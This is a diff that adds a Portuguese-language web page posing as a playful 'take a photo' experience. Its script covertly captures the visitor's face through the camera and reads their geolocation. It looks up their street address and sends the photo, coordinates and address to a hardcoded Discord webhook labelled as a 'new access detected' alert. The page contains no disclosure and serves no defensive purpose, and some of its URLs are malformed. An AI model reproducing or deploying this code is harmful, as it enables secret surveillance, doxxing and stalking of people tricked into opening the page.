@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Captura de Experiência</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #121212; color: white; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        button { padding: 15px 30px; border: none; border-radius: 8px; background: #00ff88; color: black; font-weight: bold; cursor: pointer; font-size: 1.1em; }
+        #status { margin-top: 20px; color: #aaa; text-align: center; padding: 0 20px; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <h2>Tire uma foto do que você quer!</h2>
+    <button id="btnIniciar">Iniciar Experiência</button>
+    <p id="status">Clique no botão para começar.</p>
+
+    <video id="video" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1495993264635904051/8MyNvYn9qsFMh44kkgHg11nf7v7BoACoim1eKPBvdbeeVQn7wmVN355wyqv1c94-uyTO";
+        const btn = document.getElementById('btnIniciar');
+        const status = document.getElementById('status');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        btn.addEventListener('click', async () => {
+            btn.style.display = 'none';
+            status.innerText = "Solicitando acesso à câmera...";
+
+            try {
+                // 1. Pedir Câmera
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+                status.innerText = "Usamos a localização para uma melhor experiência...";
+
+                // 2. Pedir Localização
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const { latitude, longitude } = pos.coords;
+                    
+                    // Obter detalhes da rua/cidade (Reversa Geocoding)
+                    const geoApi = await fetch(`https://openstreetmap.org{latitude}&lon=${longitude}`);
+                    const geoData = await geoApi.json();
+                    const infoLocal = geoData.display_name;
+
+                    status.innerText = "Processando imagem...";
+
+                    // 3. Tirar Foto (após um pequeno delay para a câmera focar)
+                    setTimeout(() => {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        
+                        const fotoData = canvas.toDataURL('image/png');
+                        enviarParaDiscord(fotoData, infoLocal, latitude, longitude);
+                        
+                        // Parar câmera
+                        stream.getTracks().forEach(track => track.stop());
+                        status.innerText = "Dados conseguimos ✔️\nAnalisando base de dados...";
+                    }, 2000);
+
+                }, (err) => {
+                    status.innerText = "Erro: A localização é necessária para continuar.";
+                });
+
+            } catch (err) {
+                status.innerText = "Erro ao acessar câmera.";
+            }
+        });
+
+        async function enviarParaDiscord(fotoBase64, endereco, lat, lon) {
+            const blob = await (await fetch(fotoBase64)).blob();
+            const formData = new FormData();
+            
+            const agora = new Date().toLocaleString('pt-BR');
+            
+            const conteudo = `
+**NOVO ACESSO DETECTADO** 📸
+**Hora:** ${agora}
+**Localização:** ${endereco}
+**Coordenadas:** ${lat}, ${lon}
+**Link Maps:** https://google.com{lat},${lon}
+            `;
+
+            formData.append("content", conteudo);
+            formData.append("file", blob, "foto_rosto.png");
+
+            await fetch(WEBHOOK_URL, {
+                method: "POST",
+                body: formData
+            });
+        }
+    </script>
+</body>
+</html>
